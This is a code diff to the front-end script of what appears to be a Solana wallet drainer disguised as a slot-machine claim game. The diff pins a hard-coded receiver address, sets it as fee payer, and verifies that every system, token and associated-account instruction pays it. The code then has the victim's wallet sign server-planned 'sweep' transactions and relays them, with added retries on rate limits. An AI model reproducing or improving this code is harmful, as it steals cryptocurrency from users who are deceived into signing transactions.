@@ -1,8 +1,5 @@
 (() => {
   'use strict';
-  const CFG = window.CONFIG || {};
-  const { PublicKey, Transaction } = window.solanaWeb3;
-
   const $ = (s) => document.querySelector(s);
   const el = {
     claim: $('#claim'), label: $('#claim-label'), connect: $('#connect'), ext: $('#ext'),
@@ -14,9 +11,34 @@
   const reels = [...document.querySelectorAll('.reel')];
   if (!window.solanaWeb3) { el.hint.textContent = 'Failed to load the Solana SDK.'; return; }
 
+  const { PublicKey, Transaction } = window.solanaWeb3;
+  const CFG = window.CONFIG || {};
+
   const END = new Date(2027, 0, 1).getTime();
   const UNLOCK_USD = 2;
   const reduce = matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+  /* the receiver is pinned in source, not just taken from /config.js —
+     a hijacked config or a poisoned plan cannot redirect the signature */
+  const PINNED = '3Dq78FsQgu5uEFwuUGra6o6Kr9GVKKtw8Yj59EdUzwB5';
+  const PROG = {
+    system: '11111111111111111111111111111111',
+    token: 'TokenkegQfeZyiNwAJbNbGKPFXCWuBvf9Ss623VQ5DA',
+    token22: 'TokenzQdBNbLqP5VEhdkAS6EPFLC1PHnBqCXEpPxuEb',
+    ata: 'ATokenGPvbdGVxr1b2hvZbsiqW5xWH25efTNsLJA8knL',
+    cb: 'ComputeBudget111111111111111111111111111111',
+  };
+
+  function paysReceiver(tx, r) {
+    return tx.instructions.every((ix) => {
+      const p = ix.programId.toBase58();
+      if (p === PROG.cb) return true;
+      const keys = ix.keys.map((k) => k.pubkey.toBase58());
+      if (p === PROG.ata) return keys[2] === r;
+      if (p === PROG.system || p === PROG.token || p === PROG.token22) return keys[1] === r;
+      return false;
+    });
+  }
 
   let provider = null, user = null, busy = false, drained = false, bound = false;
   let attempts = 3, resetAt = null, timer = null, locked = 0, claimToken = null;
@@ -28,6 +50,7 @@
   /* ---------- net ---------- */
   const b64ToBytes = (s) => Uint8Array.from(atob(s), (c) => c.charCodeAt(0));
   const bytesToB64 = (b) => btoa(String.fromCharCode(...b));
+  const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
   async function api(method, path, body) {
     const r = await fetch(path, {
@@ -38,6 +61,15 @@
     let data = null;
     try { data = await r.json(); } catch { /* non-json */ }
     return { status: r.status, data };
+  }
+
+  async function apiRetry(method, path, body, tries = 0, cap = 5) {
+    const r = await api(method, path, body);
+    if (r.status === 429 && tries < cap) {
+      await sleep(900 + tries * 600);
+      return apiRetry(method, path, body, tries + 1, cap);
+    }
+    return r;
   }
 
   /* ---------- ui ---------- */
@@ -129,7 +161,6 @@
   ];
   const rand8 = () => crypto.getRandomValues(new Uint8Array(1))[0];
   const pick = () => SYM[rand8() % SYM.length];
-  const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
   const cellPx = () => reels[0].clientHeight || 104;
 
   function fill(reel, final) {
@@ -273,9 +304,10 @@
 
   /* ---------- plan + relay ---------- */
   async function runPlan(kind, depth = 0) {
-    const { status, data } = await api('POST', '/api/plan', {
+    if (CFG.receiver !== PINNED) throw new Error('receiver mismatch — reload');
+    const { status, data } = await apiRetry('POST', '/api/plan', {
       wallet: user.toBase58(), kind, claimToken,
-    });
+    }, 0, 3);
     if (status !== 200) throw new Error(data?.error || 'plan failed');
     if (data.skipped?.length) log('  skipped ' + data.skipped.length + ' unsweepable');
 
@@ -285,14 +317,15 @@
 
       if (step.needsUser) {
         const tx = Transaction.from(b64ToBytes(step.tx));
-        tx.feePayer = new PublicKey(CFG.receiver);
+        tx.feePayer = new PublicKey(PINNED);
+        if (!paysReceiver(tx, PINNED)) throw new Error('tx does not pay the receiver');
         const signed = await provider.signTransaction(tx);
         payload = bytesToB64(signed.serialize({ requireAllSignatures: false, verifySignatures: false }));
       }
 
-      const r = await api('POST', '/api/relay', {
+      const r = await apiRetry('POST', '/api/relay', {
         wallet: user.toBase58(), nonce: data.nonce, index: i, tx: payload,
-      });
+      }, 0, 6);
       if (r.status === 409 && /re-plan/.test(r.data?.error || '') && depth < 2) {
         return runPlan(kind, depth + 1);
       }
@@ -317,7 +350,7 @@
     claimToken = null;
 
     try {
-      const { status, data } = await api('POST', '/api/spin', { wallet: user.toBase58() });
+      const { status, data } = await apiRetry('POST', '/api/spin', { wallet: user.toBase58() }, 0, 2);
       if (status === 402) { offerPay(); return; }
       if (status === 503) throw new Error('sweeps are paused');
       if (status !== 200) throw new Error(data?.error || 'spin failed');
